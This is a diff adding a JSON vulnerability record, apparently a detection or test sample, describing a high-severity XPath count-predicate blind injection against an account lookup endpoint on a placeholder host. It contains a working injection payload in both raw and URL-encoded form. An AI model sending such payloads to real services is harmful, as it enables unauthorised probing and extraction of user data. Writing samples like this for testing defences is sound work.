@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0074",
+  "vuln_type": "xpath_injection",
+  "cwe": "CWE-643",
+  "title": "账号查询接口 XPath count 谓词注入",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "cfg.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://cfg.example.com/api/user/find?xml=%27%20or%20count%28%2F%2Fuser%29%3D1%20or%20%27",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://cfg.example.com/"
+    },
+    "query": {"xml": "' or count(//user)=1 or '"},
+    "client_ip": "203.0.113.130"
+  },
+  "description": "变体样本：XPath count 谓词布尔盲注，走 default 兜底策略组合"
+}
